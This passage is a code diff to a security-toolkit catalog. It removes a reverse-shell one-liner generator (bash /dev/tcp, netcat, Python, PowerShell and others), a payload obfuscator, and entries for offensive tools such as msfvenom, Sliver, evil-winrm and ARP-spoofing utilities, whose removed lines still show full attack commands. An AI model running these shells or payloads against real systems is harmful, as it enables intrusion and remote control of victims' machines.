@@ -58,42 +58,12 @@ const B = {
     const d = (x) => JSON.stringify(JSON.parse(b64d(x.replace(/-/g, "+").replace(/_/g, "/"))), null, 2);
     return "HEADER\n" + d(p[0]) + "\n\nPAYLOAD\n" + d(p[1]);
   } }], "Paste a JWT (header.payload.signature)"),
-  obfuscate: (r) => io(r, [
-    { label: "Base64", fn: b64e },
-    { label: "Hex \\xNN", fn: (s) => [...enc.encode(s)].map((b) => "\\x" + b.toString(16).padStart(2, "0")).join("") },
-    { label: "URL", fn: (s) => [...enc.encode(s)].map((b) => "%" + b.toString(16).padStart(2, "0")).join("") },
-    { label: "Unicode", fn: (s) => s.split("").map((c) => "\\u" + c.charCodeAt(0).toString(16).padStart(4, "0")).join("") },
-  ], "Payload to obfuscate"),
   baseconv: (r) => io(r, [
     // BigInt keeps full precision above 2^53 (parseInt/Number would round).
     { label: "-> bin", fn: (s) => BigInt(s.trim()).toString(2) }, { label: "-> oct", fn: (s) => BigInt(s.trim()).toString(8) },
     { label: "-> hex", fn: (s) => BigInt(s.trim()).toString(16) }, { label: "hex -> dec", fn: (s) => BigInt("0x" + s.trim().replace(/^0x/i, "")).toString(10) },
     { label: "bin -> dec", fn: (s) => BigInt("0b" + s.trim().replace(/^0b/i, "")).toString(10) },
   ], "A number"),
-
-  revshell: (r) => {
-    r.innerHTML = `
-      <div class="tk-row"><input class="tk-f" id="rs-ip" placeholder="LHOST e.g. 10.0.0.1">
-      <input class="tk-f" id="rs-port" placeholder="LPORT" value="4444" style="max-width:110px"></div>
-      <div class="tk-btns" id="rs-langs"></div><pre class="tk-out" id="rs-out"></pre>`;
-    const langs = {
-      bash: (i, p) => `bash -i >& /dev/tcp/${i}/${p} 0>&1`,
-      "bash UDP": (i, p) => `sh -i >& /dev/udp/${i}/${p} 0>&1`,
-      nc: (i, p) => `nc -e /bin/sh ${i} ${p}`,
-      "nc mkfifo": (i, p) => `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ${i} ${p} >/tmp/f`,
-      python3: (i, p) => `python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("${i}",${p}));[os.dup2(s.fileno(),f) for f in(0,1,2)];import pty;pty.spawn("/bin/sh")'`,
-      php: (i, p) => `php -r '$s=fsockopen("${i}",${p});exec("/bin/sh -i <&3 >&3 2>&3");'`,
-      perl: (i, p) => `perl -e 'use Socket;$i="${i}";$p=${p};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'`,
-      powershell: (i, p) => `powershell -nop -c "$c=New-Object System.Net.Sockets.TCPClient('${i}',${p});$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($n=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$n);$r=(iex $d 2>&1|Out-String);$s.Write(([text.encoding]::ASCII).GetBytes($r),0,$r.Length)}"`,
-      ruby: (i, p) => `ruby -rsocket -e 'exit if fork;c=TCPSocket.new("${i}","${p}");loop{c.write(\`#{c.gets}\`)}'`,
-    };
-    r.querySelector("#rs-langs").innerHTML = Object.keys(langs).map((l) => `<button class="btn sm" data-l="${l}">${l}</button>`).join("");
-    r.querySelector("#rs-langs").onclick = (e) => {
-      const b = e.target.closest("button[data-l]"); if (!b) return;
-      const i = r.querySelector("#rs-ip").value.trim(), p = r.querySelector("#rs-port").value.trim();
-      r.querySelector("#rs-out").textContent = langs[b.dataset.l](i, p);
-    };
-  },
 
   subnet: (r) => io(r, [{ label: "Calculate", fn: (s) => {
     const [ip, bs] = s.trim().split("/"); const bits = +bs, oct = (ip || "").split(".").map(Number);
@@ -209,8 +179,6 @@ export const CATALOG = [
   { id: "uuid", name: "UUID generator", cat: "Text", kind: "browser", desc: "Random UUID v4", render: B.uuid },
   { id: "epoch", name: "Epoch converter", cat: "Text", kind: "browser", desc: "Unix time <-> date", render: B.epoch },
   { id: "subnet", name: "Subnet calculator", cat: "Network", kind: "browser", desc: "CIDR -> network / range / hosts", render: B.subnet },
-  { id: "revshell", name: "Reverse shell", cat: "Payloads", kind: "browser", desc: "Reverse-shell one-liners, 9 flavors", render: B.revshell },
-  { id: "obfuscate", name: "Payload obfuscator", cat: "Payloads", kind: "browser", desc: "Base64 / hex / url / unicode", render: B.obfuscate },
   { id: "jsonfmt", name: "JSON formatter", cat: "Data", kind: "browser", desc: "Pretty-print or minify JSON", render: B.jsonfmt },
   { id: "csvjson", name: "CSV to JSON", cat: "Data", kind: "browser", desc: "Convert CSV into JSON", render: B.csvjson },
   { id: "unicode", name: "Unicode inspector", cat: "Data", kind: "browser", desc: "Character code points", render: B.unicode },
@@ -239,47 +207,19 @@ export const CATALOG = [
   // --- local (run on your machine; a website can't) ---
   ...[
     ["nmap", "Nmap", "Recon", "Port/service scanner", "sudo apt install -y nmap"],
-    ["masscan", "masscan", "Recon", "Mass IP port scanner", "sudo apt install -y masscan"],
     ["rustscan", "RustScan", "Recon", "Fast port scanner", "sudo apt install -y rustscan"],
     ["subfinder", "subfinder", "Recon", "Subdomain discovery", "go install github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest"],
     ["amass", "amass", "Recon", "Attack-surface mapping", "sudo apt install -y amass"],
-    ["theharvester", "theHarvester", "Recon", "OSINT emails/hosts", "sudo apt install -y theharvester"],
     ["httpx", "httpx", "Recon", "HTTP probing", "go install github.com/projectdiscovery/httpx/cmd/httpx@latest"],
-    ["gobuster", "gobuster", "Web", "Dir/vhost brute", "sudo apt install -y gobuster"],
-    ["ffuf", "ffuf", "Web", "Web fuzzer", "sudo apt install -y ffuf"],
-    ["feroxbuster", "feroxbuster", "Web", "Content discovery", "sudo apt install -y feroxbuster"],
     ["nikto", "Nikto", "Web", "Web server scanner", "sudo apt install -y nikto"],
-    ["wafw00f", "wafw00f", "Web", "WAF fingerprint", "sudo apt install -y wafw00f"],
-    ["sqlmap", "sqlmap", "Web", "SQLi automation", "sudo apt install -y sqlmap"],
-    ["dalfox", "Dalfox", "Web", "XSS scanner", "go install github.com/hahwul/dalfox/v2@latest"],
     ["katana", "katana", "Web", "Crawler", "go install github.com/projectdiscovery/katana/cmd/katana@latest"],
-    ["hydra", "hydra", "Passwords", "Login brute-forcer", "sudo apt install -y hydra"],
-    ["hashcat", "hashcat", "Passwords", "GPU hash cracking", "sudo apt install -y hashcat"],
-    ["john", "John the Ripper", "Passwords", "Password cracker", "sudo apt install -y john"],
-    ["crackmapexec", "CrackMapExec", "Passwords", "AD/SMB sweep", "pipx install crackmapexec"],
-    ["metasploit", "Metasploit", "Exploitation", "Exploit framework", "sudo apt install -y metasploit-framework"],
-    ["searchsploit", "searchsploit", "Exploitation", "Exploit-DB search", "sudo apt install -y exploitdb"],
-    ["impacket", "impacket", "Post-ex", "Windows/AD tooling", "pipx install impacket"],
-    ["linpeas", "LinPEAS", "Post-ex", "Linux privesc audit", "curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh -o linpeas.sh"],
-    ["aircrack", "aircrack-ng", "Wireless", "Wi-Fi cracking suite", "sudo apt install -y aircrack-ng"],
-    ["wifite", "wifite", "Wireless", "Automated Wi-Fi attacks", "sudo apt install -y wifite"],
-    ["proxychains", "proxychains", "Anonymity", "Route tools via proxy", "sudo apt install -y proxychains4"],
-    ["tor", "Tor", "Anonymity", "Onion routing", "sudo apt install -y tor"],
     ["dnsx", "dnsx", "Recon", "Fast DNS toolkit", "go install github.com/projectdiscovery/dnsx/cmd/dnsx@latest"],
     ["assetfinder", "assetfinder", "Recon", "Find related domains", "go install github.com/tomnomnom/assetfinder@latest"],
     ["waybackurls", "waybackurls", "Recon", "Archived URL discovery", "go install github.com/tomnomnom/waybackurls@latest"],
     ["whatweb", "WhatWeb", "Recon", "Web tech fingerprint", "sudo apt install -y whatweb"],
     ["dnsrecon", "dnsrecon", "Recon", "DNS enumeration", "sudo apt install -y dnsrecon"],
     ["gitleaks", "Gitleaks", "Recon", "Find secrets in repos", "go install github.com/gitleaks/gitleaks/v8@latest"],
-    ["arjun", "Arjun", "Web", "HTTP parameter discovery", "pipx install arjun"],
-    ["dirb", "dirb", "Web", "Directory brute-forcer", "sudo apt install -y dirb"],
-    ["wfuzz", "wfuzz", "Web", "Web fuzzer", "sudo apt install -y wfuzz"],
     ["nuclei", "nuclei", "Web", "Template-based scanner", "go install github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest"],
-    ["commix", "commix", "Web", "Command-injection exploiter", "sudo apt install -y commix"],
-    ["medusa", "medusa", "Passwords", "Parallel brute-forcer", "sudo apt install -y medusa"],
-    ["patator", "patator", "Passwords", "Multi-purpose brute-forcer", "pipx install patator"],
-    ["responder", "Responder", "Post-ex", "LLMNR/NBT-NS poisoner", "pipx install responder"],
-    ["bloodhound", "BloodHound", "Post-ex", "AD attack-path mapping", "sudo apt install -y bloodhound"],
     ["wireshark", "Wireshark", "Sniffing", "Packet analyzer (GUI)", "sudo apt install -y wireshark"],
     ["tcpdump", "tcpdump", "Sniffing", "CLI packet capture", "sudo apt install -y tcpdump"],
     ["binwalk", "binwalk", "Forensics", "Firmware/file carving", "sudo apt install -y binwalk"],
@@ -396,30 +336,6 @@ export const CATALOG = [
   },
 
   {
-    id: "recon-ng",
-    name: "Recon-ng",
-    cat: "Recon",
-    kind: "local",
-    desc: "Full-featured web reconnaissance framework with independent modules and database interaction",
-    install: "sudo apt install -y recon-ng",
-    usage: [
-      "recon-ng",
-      "recon-ng -w my_workspace",
-      "recon-cli -m recon/domains-hosts/hackertarget -o SOURCE=example.com -x",
-      "recon-ng -w test -C 'marketplace install all'",
-      "recon-ng -w test -C 'modules load recon/domains-hosts/brute_hosts'",
-    ],
-    flags: [
-      { flag: "-w", desc: "Specify or create a workspace name" },
-      { flag: "-m", desc: "Load a specific module" },
-      { flag: "-C", desc: "Pass a framework command on the command line" },
-      { flag: "-x", desc: "Execute the loaded module immediately" },
-      { flag: "-o", desc: "Set a module option (KEY=VALUE)" },
-    ],
-    links: "https://github.com/lanmaster53/recon-ng",
-  },
-
-  {
     id: "spiderfoot",
     name: "SpiderFoot",
     cat: "Recon",
@@ -429,7 +345,7 @@ export const CATALOG = [
     usage: [
       "spiderfoot -l 127.0.0.1:5001",
       "spiderfoot -s example.com -t INTERNET_NAME,IP_ADDRESS -o tab",
-      "spiderfoot -s example.com -m sfp_dnsresolve,sfp_dnsbrute",
+      "spiderfoot -s example.com -m sfp_dnsresolve",
       "spiderfoot -s john@example.com -t EMAILADDR",
       "spiderfoot -s example.com -o csv -F output.csv",
     ],
@@ -520,80 +436,6 @@ export const CATALOG = [
   },
 
   {
-    id: "uncover",
-    name: "uncover",
-    cat: "Recon",
-    kind: "local",
-    desc: "Quickly discover exposed hosts on the internet using multiple search engines (Shodan, Censys, Fofa, Hunter)",
-    install: "go install github.com/projectdiscovery/uncover/cmd/uncover@latest",
-    usage: [
-      "uncover -q 'apache country:US' -e shodan",
-      "uncover -q 'ssl.cert.subject.cn:example.com' -e censys",
-      "uncover -q 'title:\"login\"' -e fofa",
-      "uncover -q 'org:\"Example Inc\"' -e shodan -f ip,port,host",
-      "echo 'nginx' | uncover -e shodan,censys",
-    ],
-    flags: [
-      { flag: "-q", desc: "Search query" },
-      { flag: "-e", desc: "Search engine: shodan, censys, fofa, hunter, quake" },
-      { flag: "-f", desc: "Fields to display (ip, port, host)" },
-      { flag: "-l", desc: "Limit number of results per engine" },
-      { flag: "-o", desc: "Output file" },
-      { flag: "-silent", desc: "Show only results" },
-    ],
-    links: "https://github.com/projectdiscovery/uncover",
-  },
-
-  {
-    id: "alterx",
-    name: "alterx",
-    cat: "Recon",
-    kind: "local",
-    desc: "Fast subdomain wordlist generator using DSL-based patterns for permutation and alteration",
-    install: "go install github.com/projectdiscovery/alterx/cmd/alterx@latest",
-    usage: [
-      "echo example.com | alterx",
-      "echo sub.example.com | alterx -enrich",
-      "alterx -l subdomains.txt -p '{{word}}.{{suffix}}'",
-      "echo api.example.com | alterx -en -o permutations.txt",
-      "subfinder -d example.com | alterx | dnsx -silent",
-    ],
-    flags: [
-      { flag: "-l", desc: "Input file with subdomains" },
-      { flag: "-p", desc: "Custom permutation pattern using DSL" },
-      { flag: "-en / -enrich", desc: "Enable enrichment with default wordlist" },
-      { flag: "-o", desc: "Output file" },
-      { flag: "-limit", desc: "Limit the number of permutations" },
-      { flag: "-silent", desc: "Show only results" },
-    ],
-    links: "https://github.com/projectdiscovery/alterx",
-  },
-
-  {
-    id: "puredns",
-    name: "puredns",
-    cat: "Recon",
-    kind: "local",
-    desc: "Fast domain resolver and subdomain bruteforcing tool that uses massdns under the hood",
-    install: "go install github.com/d3mondev/puredns/v2@latest",
-    usage: [
-      "puredns bruteforce wordlist.txt example.com",
-      "puredns resolve subdomains.txt",
-      "puredns bruteforce wordlist.txt example.com --resolvers resolvers.txt",
-      "puredns resolve subs.txt -q --write alive.txt",
-      "puredns bruteforce best-dns-wordlist.txt example.com --rate-limit 500",
-    ],
-    flags: [
-      { flag: "--resolvers", desc: "File with trusted DNS resolvers" },
-      { flag: "--rate-limit", desc: "Limit queries per second" },
-      { flag: "-q", desc: "Quiet mode, only show results" },
-      { flag: "--write", desc: "Output file for valid domains" },
-      { flag: "--wildcard-batch", desc: "Batch size for wildcard detection" },
-    ],
-    links: "https://github.com/d3mondev/puredns",
-  },
-
-  {
     id: "naabu",
     name: "naabu",
     cat: "Recon",
@@ -622,57 +464,6 @@ export const CATALOG = [
   // ---------------------------------------------------------------------------
   //  Web
   // ---------------------------------------------------------------------------
-
-  {
-    id: "paramspider",
-    name: "ParamSpider",
-    cat: "Web",
-    kind: "local",
-    desc: "Mining parameters from dark corners of web archives for bug bounty hunting and web application testing",
-    install: "pip install paramspider",
-    usage: [
-      "paramspider -d example.com",
-      "paramspider -d example.com --exclude woff,css,js,png,jpg",
-      "paramspider -d example.com --level high",
-      "paramspider -d example.com -o params.txt",
-      "paramspider -d example.com --subs",
-    ],
-    flags: [
-      { flag: "-d", desc: "Target domain" },
-      { flag: "--exclude", desc: "Comma-separated extensions to exclude" },
-      { flag: "--level", desc: "URL depth level: low, medium, high" },
-      { flag: "-o", desc: "Output file for discovered parameters" },
-      { flag: "--subs", desc: "Include subdomains" },
-      { flag: "--placeholder", desc: "Placeholder for parameter values (default FUZZ)" },
-    ],
-    links: "https://github.com/devanshbatham/ParamSpider",
-  },
-
-  {
-    id: "xsstrike",
-    name: "XSStrike",
-    cat: "Web",
-    kind: "local",
-    desc: "Advanced XSS detection suite with fuzzing engine, context analysis, and WAF detection/evasion",
-    install: "pip install xsstrike",
-    usage: [
-      "xsstrike -u 'https://example.com/page?q=test'",
-      "xsstrike -u 'https://example.com/search' --data 'query=test'",
-      "xsstrike -u 'https://example.com/page?q=test' --crawl",
-      "xsstrike -u 'https://example.com/page?q=test' --fuzzer",
-      "xsstrike -u 'https://example.com/page?q=test' --blind",
-    ],
-    flags: [
-      { flag: "-u", desc: "Target URL with parameter" },
-      { flag: "--data", desc: "POST data string" },
-      { flag: "--crawl", desc: "Crawl the target and test all forms" },
-      { flag: "--fuzzer", desc: "Fuzz for filter/WAF detection" },
-      { flag: "--blind", desc: "Test for blind XSS using a callback" },
-      { flag: "-t", desc: "Number of threads (default 2)" },
-      { flag: "--headers", desc: "Custom headers as JSON string" },
-    ],
-    links: "https://github.com/s0md3v/XSStrike",
-  },
 
   {
     id: "sslyze",
@@ -725,82 +516,6 @@ export const CATALOG = [
   },
 
   {
-    id: "jwt-tool",
-    name: "jwt_tool",
-    cat: "Web",
-    kind: "local",
-    desc: "JWT security testing toolkit -- test for known JWT attacks including none algorithm and key confusion",
-    install: "pip install jwt-tool",
-    usage: [
-      "jwt_tool eyJ0eXAi...",
-      "jwt_tool eyJ0eXAi... -T",
-      "jwt_tool eyJ0eXAi... -X a",
-      "jwt_tool eyJ0eXAi... -C -d wordlist.txt",
-      "jwt_tool eyJ0eXAi... -X k -pk public.pem",
-    ],
-    flags: [
-      { flag: "-T", desc: "Tamper with token values interactively" },
-      { flag: "-X a", desc: "Test all known exploit algorithms" },
-      { flag: "-X k", desc: "Key confusion attack (RS256 -> HS256)" },
-      { flag: "-C", desc: "Crack the HMAC secret with a dictionary" },
-      { flag: "-d", desc: "Wordlist file for cracking" },
-      { flag: "-pk", desc: "Public key file for key confusion attack" },
-      { flag: "-I", desc: "Inject inline claim modifications" },
-    ],
-    links: "https://github.com/ticarpi/jwt_tool",
-  },
-
-  {
-    id: "nosqlmap",
-    name: "NoSQLMap",
-    cat: "Web",
-    kind: "local",
-    desc: "Automated NoSQL database enumeration and web application exploitation tool for MongoDB and CouchDB",
-    install: "pip install nosqlmap",
-    usage: [
-      "nosqlmap",
-      "nosqlmap -u 'http://example.com/login' --data 'user=admin&pass=test'",
-      "nosqlmap --attack 1 -u 'http://example.com/api'",
-      "nosqlmap -u 'http://example.com/search?q=test' --method GET",
-      "nosqlmap --dbPort 27017 --dbAddr 10.0.0.5",
-    ],
-    flags: [
-      { flag: "-u", desc: "Target URL" },
-      { flag: "--data", desc: "POST data string" },
-      { flag: "--method", desc: "HTTP method (GET or POST)" },
-      { flag: "--attack", desc: "Attack type: 1=boolean, 2=timing" },
-      { flag: "--dbPort", desc: "Target database port" },
-      { flag: "--dbAddr", desc: "Direct database IP address" },
-    ],
-    links: "https://github.com/codingo/NoSQLMap",
-  },
-
-  {
-    id: "graphqlmap",
-    name: "GraphQLmap",
-    cat: "Web",
-    kind: "local",
-    desc: "Scripting engine to interact with GraphQL endpoints for pentesting -- introspection, injection, batching",
-    install: "pip install graphqlmap",
-    usage: [
-      "graphqlmap -u https://example.com/graphql",
-      "graphqlmap -u https://example.com/graphql --method POST",
-      "graphqlmap -u https://example.com/graphql -v --dump",
-      "graphqlmap -u https://example.com/graphql --inject '{user(id:\"1 OR 1=1\"){name}}'",
-      "graphqlmap -u https://example.com/graphql --headers '{\"Auth\": \"Bearer tok\"}'",
-    ],
-    flags: [
-      { flag: "-u", desc: "Target GraphQL endpoint URL" },
-      { flag: "--method", desc: "HTTP method: GET or POST" },
-      { flag: "--dump", desc: "Dump the entire schema via introspection" },
-      { flag: "--inject", desc: "Custom injection query" },
-      { flag: "-v", desc: "Verbose output" },
-      { flag: "--headers", desc: "Custom HTTP headers as JSON" },
-    ],
-    links: "https://github.com/swisskyrepo/GraphQLmap",
-  },
-
-  {
     id: "corscanner",
     name: "CORScanner",
     cat: "Web",
@@ -824,263 +539,9 @@ export const CATALOG = [
     links: "https://github.com/chenjj/CORScanner",
   },
 
-  {
-    id: "crlfuzz",
-    name: "CRLFuzz",
-    cat: "Web",
-    kind: "local",
-    desc: "Fast tool to scan CRLF injection vulnerabilities that can lead to HTTP response splitting attacks",
-    install: "go install github.com/dwisiswant0/crlfuzz/cmd/crlfuzz@latest",
-    usage: [
-      "crlfuzz -u 'https://example.com'",
-      "crlfuzz -l urls.txt",
-      "crlfuzz -u 'https://example.com' -o results.txt",
-      "crlfuzz -l urls.txt -c 50 -s",
-      "cat urls.txt | crlfuzz -s",
-    ],
-    flags: [
-      { flag: "-u", desc: "Target URL" },
-      { flag: "-l", desc: "File containing list of URLs" },
-      { flag: "-o", desc: "Output file" },
-      { flag: "-c", desc: "Concurrency level (default 25)" },
-      { flag: "-s", desc: "Silent mode, only show vulnerable URLs" },
-      { flag: "-x", desc: "HTTP method to use (default GET)" },
-    ],
-    links: "https://github.com/dwisiswant0/crlfuzz",
-  },
-
-  {
-    id: "smuggler",
-    name: "Smuggler",
-    cat: "Web",
-    kind: "local",
-    desc: "HTTP request smuggling and desync testing tool to detect CL.TE and TE.CL vulnerabilities",
-    install: "git clone https://github.com/defparam/smuggler.git && cd smuggler && pip install -r requirements.txt",
-    usage: [
-      "python smuggler.py -u https://example.com",
-      "python smuggler.py -u https://example.com -m CL-TE",
-      "python smuggler.py -q -u https://example.com",
-      "cat urls.txt | python smuggler.py",
-      "python smuggler.py -u https://example.com --timeout 5",
-    ],
-    flags: [
-      { flag: "-u", desc: "Target URL" },
-      { flag: "-m", desc: "Mutation type: CL-TE, TE-CL, CL-CL, TE-TE" },
-      { flag: "-q", desc: "Quiet mode, show only vulnerable results" },
-      { flag: "--timeout", desc: "Socket timeout in seconds" },
-      { flag: "-l", desc: "Log file for results" },
-    ],
-    links: "https://github.com/defparam/smuggler",
-  },
-
-  // ---------------------------------------------------------------------------
-  //  Exploitation
-  // ---------------------------------------------------------------------------
-
-  {
-    id: "msfvenom",
-    name: "msfvenom",
-    cat: "Exploitation",
-    kind: "local",
-    desc: "Metasploit payload generator and encoder -- create shellcode, executables, and scripts for various platforms",
-    install: "sudo apt install -y metasploit-framework",
-    usage: [
-      "msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.0.1 LPORT=4444 -f exe -o shell.exe",
-      "msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.0.0.1 LPORT=4444 -f elf -o shell.elf",
-      "msfvenom -p php/meterpreter/reverse_tcp LHOST=10.0.0.1 LPORT=4444 -f raw -o shell.php",
-      "msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.0.1 LPORT=4444 -e x86/shikata_ga_nai -i 5 -f exe -o encoded.exe",
-      "msfvenom -l payloads | grep windows",
-    ],
-    flags: [
-      { flag: "-p", desc: "Payload to use (e.g. windows/meterpreter/reverse_tcp)" },
-      { flag: "-f", desc: "Output format: exe, elf, raw, python, c, js, etc." },
-      { flag: "-o", desc: "Output file path" },
-      { flag: "-e", desc: "Encoder to use (e.g. x86/shikata_ga_nai)" },
-      { flag: "-i", desc: "Number of encoding iterations" },
-      { flag: "-l", desc: "List available payloads, encoders, formats, etc." },
-      { flag: "-b", desc: "Bad characters to avoid (e.g. '\\x00\\x0a')" },
-    ],
-    links: "https://docs.metasploit.com/docs/using-metasploit/basics/how-to-use-msfvenom.html",
-  },
-
-  {
-    id: "evil-winrm",
-    name: "Evil-WinRM",
-    cat: "Exploitation",
-    kind: "local",
-    desc: "WinRM shell for hacking and pentesting -- supports file transfers, in-memory .NET loading, and more",
-    install: "gem install evil-winrm",
-    usage: [
-      "evil-winrm -i 10.0.0.5 -u administrator -p 'Password123!'",
-      "evil-winrm -i 10.0.0.5 -u admin -H aad3b435b51404eeaad3b435b51404ee",
-      "evil-winrm -i 10.0.0.5 -u admin -p pass -s /opt/scripts/ -e /opt/exes/",
-      "evil-winrm -i 10.0.0.5 -u admin -k -c cert.pem -K key.pem",
-      "evil-winrm -i 10.0.0.5 -u admin -p pass -P 5986 -S",
-    ],
-    flags: [
-      { flag: "-i", desc: "Target IP address" },
-      { flag: "-u", desc: "Username" },
-      { flag: "-p", desc: "Password" },
-      { flag: "-H", desc: "NTLM hash for pass-the-hash" },
-      { flag: "-s", desc: "Path to PowerShell scripts directory" },
-      { flag: "-e", desc: "Path to executables directory" },
-      { flag: "-S", desc: "Use SSL (port 5986)" },
-      { flag: "-P", desc: "Custom port" },
-    ],
-    links: "https://github.com/Hackplayers/evil-winrm",
-  },
-
-  {
-    id: "chisel",
-    name: "Chisel",
-    cat: "Exploitation",
-    kind: "local",
-    desc: "Fast TCP/UDP tunnel over HTTP, secured via SSH -- useful for pivoting through firewalls",
-    install: "go install github.com/jpillora/chisel@latest",
-    usage: [
-      "chisel server --reverse --port 8080",
-      "chisel client 10.0.0.1:8080 R:9090:127.0.0.1:9090",
-      "chisel client 10.0.0.1:8080 R:socks",
-      "chisel server --port 8080 --auth user:pass",
-      "chisel client --auth user:pass 10.0.0.1:8080 3306:10.0.0.5:3306",
-    ],
-    flags: [
-      { flag: "server", desc: "Run in server mode" },
-      { flag: "client", desc: "Run in client mode" },
-      { flag: "--reverse", desc: "Allow clients to open reverse tunnels" },
-      { flag: "--port", desc: "Server listening port (default 8080)" },
-      { flag: "--auth", desc: "Authentication credentials (user:pass)" },
-      { flag: "R:socks", desc: "Create a reverse SOCKS5 proxy" },
-    ],
-    links: "https://github.com/jpillora/chisel",
-  },
-
-  {
-    id: "ligolo-ng",
-    name: "Ligolo-ng",
-    cat: "Exploitation",
-    kind: "local",
-    desc: "Advanced tunneling and pivoting tool that creates a virtual network interface for transparent proxying",
-    install: "go install github.com/nicocha30/ligolo-ng@latest",
-    usage: [
-      "ligolo-proxy -selfcert -laddr 0.0.0.0:11601",
-      "ligolo-agent -connect attacker:11601 -ignore-cert",
-      "# In proxy console: session -> start -> ifconfig",
-      "sudo ip route add 10.10.0.0/24 dev ligolo",
-      "# In proxy console: listener_add --addr 0.0.0.0:1234 --to 127.0.0.1:1234",
-    ],
-    flags: [
-      { flag: "-selfcert", desc: "Use self-signed TLS certificate" },
-      { flag: "-laddr", desc: "Listening address for proxy" },
-      { flag: "-connect", desc: "Proxy address for agent to connect to" },
-      { flag: "-ignore-cert", desc: "Skip TLS certificate verification" },
-      { flag: "-retry", desc: "Auto-retry on connection loss" },
-    ],
-    links: "https://github.com/nicocha30/ligolo-ng",
-  },
-
-  {
-    id: "pwncat",
-    name: "pwncat-cs",
-    cat: "Exploitation",
-    kind: "local",
-    desc: "Post-exploitation platform and communication channel framework with automated privilege escalation",
-    install: "pipx install pwncat-cs",
-    usage: [
-      "pwncat-cs -lp 4444",
-      "pwncat-cs -lp 4444 -m linux",
-      "pwncat-cs connect -l -p 4444",
-      "pwncat-cs ssh://user:pass@10.0.0.5",
-      "# In pwncat: run enumerate -> run escalate.auto",
-    ],
-    flags: [
-      { flag: "-lp", desc: "Listen on a port for incoming connections" },
-      { flag: "-m", desc: "Target platform: linux, windows" },
-      { flag: "connect", desc: "Connect or listen for a session" },
-      { flag: "ssh://", desc: "Connect via SSH" },
-      { flag: "run", desc: "Execute post-exploitation modules" },
-    ],
-    links: "https://github.com/calebstewart/pwncat",
-  },
-
-  {
-    id: "sliver",
-    name: "Sliver",
-    cat: "Exploitation",
-    kind: "local",
-    desc: "Open-source C2 framework supporting implant generation, mTLS, HTTP(S), DNS, and WireGuard transports",
-    install: "curl https://sliver.sh/install | sudo bash",
-    usage: [
-      "sliver",
-      "# In console: generate --mtls 10.0.0.1 --os windows --save implant.exe",
-      "# In console: mtls --lhost 0.0.0.0 --lport 8888",
-      "# In console: http --lhost 0.0.0.0 --lport 80",
-      "# In console: sessions -> use <id> -> shell",
-    ],
-    flags: [
-      { flag: "generate", desc: "Generate a new implant binary" },
-      { flag: "--mtls", desc: "Use mutual TLS transport" },
-      { flag: "--http", desc: "Use HTTP(S) transport" },
-      { flag: "--dns", desc: "Use DNS transport" },
-      { flag: "--os", desc: "Target OS: windows, linux, darwin" },
-      { flag: "--save", desc: "Save generated implant to file" },
-    ],
-    links: "https://github.com/BishopFox/sliver",
-  },
-
   // ---------------------------------------------------------------------------
   //  Network
   // ---------------------------------------------------------------------------
-
-  {
-    id: "mitm6",
-    name: "mitm6",
-    cat: "Network",
-    kind: "local",
-    desc: "Exploit IPv6 networking to perform man-in-the-middle attacks against Windows targets via DHCPv6 and DNS",
-    install: "pipx install mitm6",
-    usage: [
-      "mitm6 -d example.local",
-      "mitm6 -d example.local -i eth0",
-      "mitm6 -d example.local --ignore-nofqdn",
-      "mitm6 -d example.local -hw dc01.example.local",
-      "mitm6 -d example.local --filter-host dc01",
-    ],
-    flags: [
-      { flag: "-d", desc: "Target domain (e.g. example.local)" },
-      { flag: "-i", desc: "Network interface to use" },
-      { flag: "--ignore-nofqdn", desc: "Respond to non-FQDN queries" },
-      { flag: "-hw", desc: "Allowlist a specific host" },
-      { flag: "--filter-host", desc: "Only target a specific host" },
-      { flag: "-a", desc: "IPv4 address to relay to" },
-    ],
-    links: "https://github.com/dirkjanm/mitm6",
-  },
-
-  {
-    id: "bettercap",
-    name: "Bettercap",
-    cat: "Network",
-    kind: "local",
-    desc: "Swiss army knife for network attacks and monitoring -- WiFi, BLE, ethernet MITM, HTTP(S) proxy, and more",
-    install: "sudo apt install -y bettercap",
-    usage: [
-      "sudo bettercap -iface eth0",
-      "sudo bettercap -iface wlan0 -eval 'wifi.recon on'",
-      "sudo bettercap -caplet http-ui",
-      "sudo bettercap -iface eth0 -eval 'net.probe on; net.recon on; net.sniff on'",
-      "sudo bettercap -iface eth0 -eval 'set arp.spoof.targets 192.168.1.50; arp.spoof on'",
-    ],
-    flags: [
-      { flag: "-iface", desc: "Network interface to use" },
-      { flag: "-eval", desc: "Run commands at startup" },
-      { flag: "-caplet", desc: "Load a caplet (script) file" },
-      { flag: "-no-history", desc: "Disable readline history" },
-      { flag: "-silent", desc: "Suppress banner and status messages" },
-      { flag: "-cpu-profile", desc: "Write CPU profile to file" },
-    ],
-    links: "https://www.bettercap.org/",
-  },
 
   {
     id: "hping3",
@@ -1160,32 +621,6 @@ export const CATALOG = [
   },
 
   {
-    id: "ettercap",
-    name: "Ettercap",
-    cat: "Network",
-    kind: "local",
-    desc: "Comprehensive suite for man-in-the-middle attacks -- ARP spoofing, DNS spoofing, and protocol dissection",
-    install: "sudo apt install -y ettercap-text-only",
-    usage: [
-      "sudo ettercap -T -q -i eth0 -M arp:remote /10.0.0.1// /10.0.0.5//",
-      "sudo ettercap -T -i eth0 -P dns_spoof",
-      "sudo ettercap -G",
-      "sudo ettercap -T -q -i eth0 -w capture.pcap -M arp /10.0.0.0/24//",
-      "sudo ettercap -T -i eth0 -F filter.ef",
-    ],
-    flags: [
-      { flag: "-T", desc: "Text-only interface" },
-      { flag: "-G", desc: "GTK graphical interface" },
-      { flag: "-i", desc: "Network interface" },
-      { flag: "-M", desc: "MITM method (arp, icmp, dhcp, port)" },
-      { flag: "-P", desc: "Load a plugin" },
-      { flag: "-w", desc: "Write captured data to pcap file" },
